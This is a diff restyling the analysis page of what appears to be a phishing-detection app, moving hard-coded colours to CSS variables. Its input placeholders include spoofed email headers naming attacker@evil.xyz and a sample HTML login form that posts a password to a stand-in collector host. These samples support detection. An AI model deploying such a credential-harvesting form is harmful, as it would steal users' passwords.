@@ -22,16 +22,11 @@ import RiskGauge from '../components/RiskGauge.jsx'
 import ShapChart from '../components/ShapChart.jsx'
 import VerdictBadge from '../components/VerdictBadge.jsx'
 
-const NEU_CARD =
-  'rounded-2xl bg-[#EFEEE9] shadow-[8px_8px_18px_#d8d6ce,-8px_-8px_18px_#ffffff]'
-const NEU_INSET =
-  'rounded-xl bg-[#EFEEE9] shadow-[inset_3px_3px_7px_#d8d6ce,inset_-3px_-3px_7px_#ffffff] focus:outline-none focus:ring-2 focus:ring-[#54745A]/30'
-const NEU_PILL =
-  'rounded-xl bg-[#EFEEE9] shadow-[inset_2px_2px_5px_#d8d6ce,inset_-2px_-2px_5px_#ffffff]'
-const NEU_BTN =
-  'rounded-xl bg-[#54745A] text-[#F6F5F0] shadow-[4px_4px_10px_#cfd0c9,-4px_-4px_10px_#ffffff] transition-all hover:bg-[#46614B] active:shadow-[inset_2px_2px_6px_#324735] disabled:opacity-60'
-const NEU_BTN_GHOST =
-  'rounded-xl bg-[#EFEEE9] text-[#434D44] shadow-[4px_4px_10px_#d8d6ce,-4px_-4px_10px_#ffffff] transition-all hover:text-[#202820] active:shadow-[inset_2px_2px_5px_#d8d6ce,inset_-2px_-2px_5px_#ffffff]'
+const NEU_CARD = 'neu-card'
+const NEU_INSET = 'neu-inset focus:outline-none focus:ring-2 focus:ring-[#C00425]/35'
+const NEU_PILL = 'neu-pill'
+const NEU_BTN = 'neu-btn transition-all disabled:opacity-60'
+const NEU_BTN_GHOST = 'neu-btn-ghost transition-all'
 
 const META = {
   email: { title: 'Email Content', subtitle: 'Paste an email or attach an .eml file for hybrid ML + SHAP analysis.', icon: Mail },
@@ -61,8 +56,8 @@ function parseHeadersText(raw) {
 function StatTile({ label, value }) {
   return (
     <div className={`${NEU_PILL} px-4 py-3`}>
-      <p className="text-[11px] font-medium uppercase tracking-wider text-[#6B746C]">{label}</p>
-      <p className="mt-1 truncate text-sm font-semibold text-[#202820]">{String(value)}</p>
+      <p className="text-[11px] font-medium uppercase tracking-wider text-[var(--ink-subtle)]">{label}</p>
+      <p className="mt-1 truncate text-sm font-semibold text-[var(--ink)]">{String(value)}</p>
     </div>
   )
 }
@@ -197,7 +192,7 @@ export default function AnalysisPage() {
   const htmlFeats = mm?.modalities?.html?.available ? mm.modalities.html.features : null
 
   return (
-    <div className="flex min-h-screen flex-col overflow-x-clip bg-[#EFEEE9] md:flex-row">
+    <div className="flex min-h-screen flex-col overflow-x-clip bg-[var(--surface-muted)] md:flex-row">
       <AppSidebar />
 
       <main className="min-w-0 flex-1 px-5 py-8 sm:px-8 lg:px-14 lg:py-10">
@@ -205,14 +200,14 @@ export default function AnalysisPage() {
           {/* Header + compact modality session tracker */}
           <header className="mb-7 flex flex-col gap-4 sm:flex-row sm:items-end sm:justify-between">
             <div className="flex items-start gap-3.5">
-              <div className={`${NEU_CARD} flex h-11 w-11 shrink-0 items-center justify-center rounded-xl text-[#54745A]`}>
+              <div className={`${NEU_CARD} flex h-11 w-11 shrink-0 items-center justify-center rounded-xl text-[var(--brand)]`}>
                 <HeaderIcon size={20} strokeWidth={1.8} />
               </div>
               <div>
-                <h1 className="text-2xl font-semibold tracking-tight text-[#202820] sm:text-[28px]">
+                <h1 className="text-2xl font-semibold tracking-tight text-[var(--ink)] sm:text-[28px]">
                   {info.title}
                 </h1>
-                <p className="mt-1 text-sm text-[#5E685F]">{info.subtitle}</p>
+                <p className="mt-1 text-sm text-[var(--ink-muted)]">{info.subtitle}</p>
               </div>
             </div>
 
@@ -224,10 +219,10 @@ export default function AnalysisPage() {
                   onClick={() => setSearchParams({ mode: key })}
                   className={`rounded-lg px-2.5 py-1 text-[11px] font-medium capitalize transition-all ${
                     mode === key
-                      ? 'bg-[#54745A] text-[#F6F5F0] shadow-xs'
+                      ? 'bg-[#C00425] text-[#FFFFFF] shadow-xs'
                       : ready
-                        ? 'bg-[#EFEEE9] text-[#3B5540] shadow-[2px_2px_5px_#d8d6ce,-2px_-2px_5px_#ffffff]'
-                        : 'bg-[#EFEEE9] text-[#8B938C] shadow-[inset_1px_1px_3px_#d8d6ce,inset_-1px_-1px_3px_#ffffff]'
+                        ? 'neu-btn-ghost text-[var(--brand-text)]'
+                        : 'neu-pill text-[var(--ink-placeholder)]'
                   }`}
                 >
                   {ready ? '● ' : '○ '}
@@ -253,14 +248,14 @@ export default function AnalysisPage() {
                     value={subject}
                     onChange={(e) => setSubject(e.target.value)}
                     placeholder="Subject (optional)"
-                    className={`${NEU_INSET} w-full px-4 py-3 text-sm text-[#202820] placeholder-[#7B847C]`}
+                    className={`${NEU_INSET} w-full px-4 py-3 text-sm text-[var(--ink)] placeholder-[#6B6B6B]`}
                   />
                   <input
                     type="text"
                     value={sender}
                     onChange={(e) => setSender(e.target.value)}
                     placeholder="Sender email (optional)"
-                    className={`${NEU_INSET} w-full px-4 py-3 text-sm text-[#202820] placeholder-[#7B847C]`}
+                    className={`${NEU_INSET} w-full px-4 py-3 text-sm text-[var(--ink)] placeholder-[#6B6B6B]`}
                   />
                 </div>
                 <textarea
@@ -268,11 +263,11 @@ export default function AnalysisPage() {
                   value={content}
                   onChange={(e) => setContent(e.target.value)}
                   placeholder="Paste full email body..."
-                  className={`${NEU_INSET} w-full resize-y px-4 py-3.5 text-sm leading-relaxed text-[#202820] placeholder-[#7B847C]`}
+                  className={`${NEU_INSET} w-full resize-y px-4 py-3.5 text-sm leading-relaxed text-[var(--ink)] placeholder-[#6B6B6B]`}
                 />
                 <div className="flex flex-wrap items-center justify-between gap-2">
                   <div className="flex flex-wrap items-center gap-4">
-                    <label className="inline-flex cursor-pointer items-center gap-2 rounded-lg px-2 py-1 text-xs font-medium text-[#5E685F] hover:text-[#202820]">
+                    <label className="inline-flex cursor-pointer items-center gap-2 rounded-lg px-2 py-1 text-xs font-medium text-[var(--ink-muted)] hover:text-[var(--ink)]">
                       <FileUp size={14} />
                       <span>{emlFile ? emlFile.name : 'Attach .eml file (optional)'}</span>
                       <input
@@ -286,7 +281,7 @@ export default function AnalysisPage() {
                         }}
                       />
                     </label>
-                    <label className="inline-flex cursor-pointer items-center gap-2 rounded-lg px-2 py-1 text-xs font-medium text-[#5E685F] hover:text-[#202820]">
+                    <label className="inline-flex cursor-pointer items-center gap-2 rounded-lg px-2 py-1 text-xs font-medium text-[var(--ink-muted)] hover:text-[var(--ink)]">
                       <ImagePlus size={14} />
                       <span>{screenshotFile ? screenshotFile.name : 'Attach screenshot (PNG/JPG)'}</span>
                       <input
@@ -308,7 +303,7 @@ export default function AnalysisPage() {
                         setEmlFile(null)
                         setScreenshotFile(null)
                       }}
-                      className="text-xs text-[#8F3C31] hover:underline"
+                      className="text-xs text-[var(--brand-text)] hover:underline"
                     >
                       Remove file
                     </button>
@@ -323,7 +318,7 @@ export default function AnalysisPage() {
                 value={url}
                 onChange={(e) => setUrl(e.target.value)}
                 placeholder="https://example.com/login"
-                className={`${NEU_INSET} w-full px-4 py-3.5 text-sm text-[#202820] placeholder-[#7B847C]`}
+                className={`${NEU_INSET} w-full px-4 py-3.5 text-sm text-[var(--ink)] placeholder-[#6B6B6B]`}
               />
             )}
 
@@ -333,7 +328,7 @@ export default function AnalysisPage() {
                 value={headersText}
                 onChange={(e) => setHeadersText(e.target.value)}
                 placeholder={'From: security@paypal.com\nReply-To: attacker@evil.xyz\nAuthentication-Results: mx; spf=fail; dkim=pass; dmarc=fail'}
-                className={`${NEU_INSET} w-full resize-y px-4 py-3.5 font-mono text-xs leading-relaxed text-[#202820] placeholder-[#7B847C]`}
+                className={`${NEU_INSET} w-full resize-y px-4 py-3.5 font-mono text-xs leading-relaxed text-[var(--ink)] placeholder-[#6B6B6B]`}
               />
             )}
 
@@ -344,20 +339,20 @@ export default function AnalysisPage() {
                   value={url}
                   onChange={(e) => setUrl(e.target.value)}
                   placeholder="Page URL (optional, used to detect external form destinations)"
-                  className={`${NEU_INSET} w-full px-4 py-3 text-sm text-[#202820] placeholder-[#7B847C]`}
+                  className={`${NEU_INSET} w-full px-4 py-3 text-sm text-[var(--ink)] placeholder-[#6B6B6B]`}
                 />
                 <textarea
                   rows={8}
                   value={htmlContent}
                   onChange={(e) => setHtmlContent(e.target.value)}
                   placeholder={'<form action="https://collector.bad.xyz/steal">\n  <input type="password" name="pw" />\n</form>'}
-                  className={`${NEU_INSET} w-full resize-y px-4 py-3.5 font-mono text-xs leading-relaxed text-[#202820] placeholder-[#7B847C]`}
+                  className={`${NEU_INSET} w-full resize-y px-4 py-3.5 font-mono text-xs leading-relaxed text-[var(--ink)] placeholder-[#6B6B6B]`}
                 />
               </div>
             )}
 
             {error && (
-              <div className="mt-5 flex items-center gap-2 rounded-xl bg-[#B85D50]/10 px-4 py-3 text-xs text-[#8F3C31]">
+              <div className="mt-5 flex items-center gap-2 rounded-xl bg-[#C00425]/10 px-4 py-3 text-xs text-[var(--brand-text)]">
                 <AlertCircle size={15} className="shrink-0" />
                 <span>{error}</span>
               </div>
@@ -381,7 +376,7 @@ export default function AnalysisPage() {
                     onClick={() => runAnalysis(true)}
                     className={`${NEU_BTN_GHOST} inline-flex items-center gap-2 px-4 py-2.5 text-sm font-medium`}
                   >
-                    <Layers size={15} className="text-[#54745A]" />
+                    <Layers size={15} className="text-[var(--brand)]" />
                     Run Combined ({populatedCount})
                   </button>
                 )}
@@ -399,7 +394,7 @@ export default function AnalysisPage() {
               <button
                 type="button"
                 onClick={handleLoadSample}
-                className="text-xs font-medium text-[#5E685F] underline-offset-4 hover:text-[#202820] hover:underline"
+                className="text-xs font-medium text-[var(--ink-muted)] underline-offset-4 hover:text-[var(--ink)] hover:underline"
               >
                 Load sample
               </button>
@@ -410,18 +405,18 @@ export default function AnalysisPage() {
           {result?.kind === 'email' && (
             <section className="mt-8 space-y-6">
               <div className={`${NEU_CARD} p-6 sm:p-8`}>
-                <div className="flex flex-col justify-between gap-3 border-b border-[#DDDBD2] pb-5 sm:flex-row sm:items-start">
+                <div className="flex flex-col justify-between gap-3 border-b border-[var(--border-soft)] pb-5 sm:flex-row sm:items-start">
                   <div>
                     <VerdictBadge classification={result.data.classification} />
-                    <h2 className="mt-2.5 text-2xl font-semibold text-[#202820]">{result.data.label}</h2>
-                    <p className="mt-1 text-xs text-[#5E685F]">
+                    <h2 className="mt-2.5 text-2xl font-semibold text-[var(--ink)]">{result.data.label}</h2>
+                    <p className="mt-1 text-xs text-[var(--ink-muted)]">
                       Record #{result.data.id} &middot; {result.data.model_backend}
                     </p>
                   </div>
                   {result.data.detected_signals?.length > 0 && (
                     <div className="flex max-w-sm flex-wrap gap-1.5 sm:justify-end">
                       {result.data.detected_signals.slice(0, 4).map((sig, i) => (
-                        <span key={i} className={`${NEU_PILL} px-2.5 py-1 text-[11px] font-medium text-[#434D44]`}>
+                        <span key={i} className={`${NEU_PILL} px-2.5 py-1 text-[11px] font-medium text-[var(--ink-soft)]`}>
                           {sig}
                         </span>
                       ))}
@@ -438,8 +433,8 @@ export default function AnalysisPage() {
               </div>
 
               <div className={`${NEU_CARD} p-6 sm:p-8`}>
-                <h3 className="text-base font-semibold text-[#202820]">SHAP Feature Attribution</h3>
-                <p className="mt-1 text-xs text-[#5E685F]">Exact local contributions computed with TreeSHAP.</p>
+                <h3 className="text-base font-semibold text-[var(--ink)]">SHAP Feature Attribution</h3>
+                <p className="mt-1 text-xs text-[var(--ink-muted)]">Exact local contributions computed with TreeSHAP.</p>
                 <div className="mt-5">
                   <ShapChart contributions={result.data.shap_contributions} />
                 </div>
@@ -447,14 +442,14 @@ export default function AnalysisPage() {
 
               <div className="grid gap-6 md:grid-cols-2">
                 <div className={`${NEU_CARD} p-6`}>
-                  <h3 className="text-sm font-semibold text-[#202820]">Explanation</h3>
-                  <p className="mt-2.5 text-sm leading-relaxed text-[#434D44]">{result.data.explanation}</p>
+                  <h3 className="text-sm font-semibold text-[var(--ink)]">Explanation</h3>
+                  <p className="mt-2.5 text-sm leading-relaxed text-[var(--ink-soft)]">{result.data.explanation}</p>
                   {result.data.extracted_urls?.length > 0 && (
-                    <div className="mt-4 space-y-2 border-t border-[#DDDBD2] pt-4">
+                    <div className="mt-4 space-y-2 border-t border-[var(--border-soft)] pt-4">
                       {result.data.extracted_urls.map((u, i) => (
                         <div key={i} className={`${NEU_PILL} px-3 py-2 text-xs`}>
-                          <div className="flex items-center gap-1.5 break-all font-medium text-[#202820]">
-                            <Link2 size={12} className="shrink-0 text-[#5E685F]" />
+                          <div className="flex items-center gap-1.5 break-all font-medium text-[var(--ink)]">
+                            <Link2 size={12} className="shrink-0 text-[var(--ink-muted)]" />
                             {u.url}
                           </div>
                         </div>
@@ -463,11 +458,11 @@ export default function AnalysisPage() {
                   )}
                 </div>
                 <div className={`${NEU_CARD} p-6`}>
-                  <h3 className="text-sm font-semibold text-[#202820]">Recommended Actions</h3>
+                  <h3 className="text-sm font-semibold text-[var(--ink)]">Recommended Actions</h3>
                   <ul className="mt-2.5 space-y-2">
                     {result.data.recommendations?.map((rec, i) => (
-                      <li key={i} className="flex items-start gap-2 text-sm text-[#434D44]">
-                        <CheckCircle2 size={15} className="mt-0.5 shrink-0 text-[#54745A]" />
+                      <li key={i} className="flex items-start gap-2 text-sm text-[var(--ink-soft)]">
+                        <CheckCircle2 size={15} className="mt-0.5 shrink-0 text-[var(--safe)]" />
                         <span>{rec}</span>
                       </li>
                     ))}
@@ -481,23 +476,23 @@ export default function AnalysisPage() {
           {mm && (
             <section className="mt-8 space-y-6">
               <div className={`${NEU_CARD} p-6 sm:p-8`}>
-                <div className="flex flex-wrap items-baseline justify-between gap-4 border-b border-[#DDDBD2] pb-4">
+                <div className="flex flex-wrap items-baseline justify-between gap-4 border-b border-[var(--border-soft)] pb-4">
                   <div>
-                    <p className="text-xs uppercase tracking-wider text-[#5E685F]">
+                    <p className="text-xs uppercase tracking-wider text-[var(--ink-muted)]">
                       Verdict &middot; Uncertainty: {mm.uncertainty_state}
                     </p>
-                    <h2 className="mt-1 text-2xl font-semibold uppercase text-[#202820]">{mm.verdict}</h2>
+                    <h2 className="mt-1 text-2xl font-semibold uppercase text-[var(--ink)]">{mm.verdict}</h2>
                   </div>
                   {mm.probability_phishing !== null && mm.probability_phishing !== undefined && (
                     <div className="text-right">
-                      <p className="text-xs text-[#5E685F]">Model Probability</p>
-                      <p className="text-2xl font-semibold text-[#202820]">
+                      <p className="text-xs text-[var(--ink-muted)]">Model Probability</p>
+                      <p className="text-2xl font-semibold text-[var(--ink)]">
                         {(mm.probability_phishing * 100).toFixed(1)}%
                       </p>
                     </div>
                   )}
                 </div>
-                <p className="mt-4 text-sm text-[#434D44]">{mm.explanation}</p>
+                <p className="mt-4 text-sm text-[var(--ink-soft)]">{mm.explanation}</p>
 
                 {urlFeats && (
                   <div className="mt-5 grid grid-cols-2 gap-3 sm:grid-cols-4">
@@ -529,20 +524,20 @@ export default function AnalysisPage() {
 
               {mm.consistency_checks?.length > 0 && (
                 <div className={`${NEU_CARD} p-6`}>
-                  <h3 className="text-sm font-semibold text-[#202820]">Cross-Modal Consistency</h3>
+                  <h3 className="text-sm font-semibold text-[var(--ink)]">Cross-Modal Consistency</h3>
                   <div className="mt-3 space-y-2.5">
                     {mm.consistency_checks.map((chk) => (
                       <div key={chk.check_name} className={`${NEU_PILL} flex items-start gap-2.5 px-4 py-3 text-xs`}>
                         {chk.status === 'inconsistent' ? (
-                          <ShieldAlert size={14} className="mt-0.5 shrink-0 text-[#B85D50]" />
+                          <ShieldAlert size={14} className="mt-0.5 shrink-0 text-[var(--brand)]" />
                         ) : (
-                          <CheckCircle2 size={14} className="mt-0.5 shrink-0 text-[#54745A]" />
+                          <CheckCircle2 size={14} className="mt-0.5 shrink-0 text-[var(--safe)]" />
                         )}
                         <div>
-                          <p className="font-semibold text-[#202820]">
-                            {chk.check_name} <span className="font-normal uppercase text-[#5E685F]">({chk.status})</span>
+                          <p className="font-semibold text-[var(--ink)]">
+                            {chk.check_name} <span className="font-normal uppercase text-[var(--ink-muted)]">({chk.status})</span>
                           </p>
-                          <p className="mt-0.5 text-[#434D44]">{chk.description}</p>
+                          <p className="mt-0.5 text-[var(--ink-soft)]">{chk.description}</p>
                         </div>
                       </div>
                     ))}
@@ -552,20 +547,20 @@ export default function AnalysisPage() {
 
               {mm.evidence?.length > 0 && (
                 <div className={`${NEU_CARD} p-6`}>
-                  <h3 className="text-sm font-semibold text-[#202820]">Extracted Evidence</h3>
+                  <h3 className="text-sm font-semibold text-[var(--ink)]">Extracted Evidence</h3>
                   <div className="mt-3 grid gap-2.5 sm:grid-cols-2">
                     {mm.evidence.map((ev, i) => (
                       <div key={i} className={`${NEU_PILL} flex items-start gap-2.5 px-4 py-3 text-xs`}>
                         {ev.direction === 'phishing' || ev.direction === 'inconsistent' ? (
-                          <ShieldAlert size={14} className="mt-0.5 shrink-0 text-[#B85D50]" />
+                          <ShieldAlert size={14} className="mt-0.5 shrink-0 text-[var(--brand)]" />
                         ) : (
-                          <CheckCircle2 size={14} className="mt-0.5 shrink-0 text-[#54745A]" />
+                          <CheckCircle2 size={14} className="mt-0.5 shrink-0 text-[var(--safe)]" />
                         )}
                         <div>
-                          <p className="font-semibold text-[#202820]">
-                            {ev.feature} <span className="font-normal uppercase text-[#5E685F]">({ev.modality})</span>
+                          <p className="font-semibold text-[var(--ink)]">
+                            {ev.feature} <span className="font-normal uppercase text-[var(--ink-muted)]">({ev.modality})</span>
                           </p>
-                          <p className="mt-0.5 text-[#434D44]">{ev.description}</p>
+                          <p className="mt-0.5 text-[var(--ink-soft)]">{ev.description}</p>
                         </div>
                       </div>
                     ))}
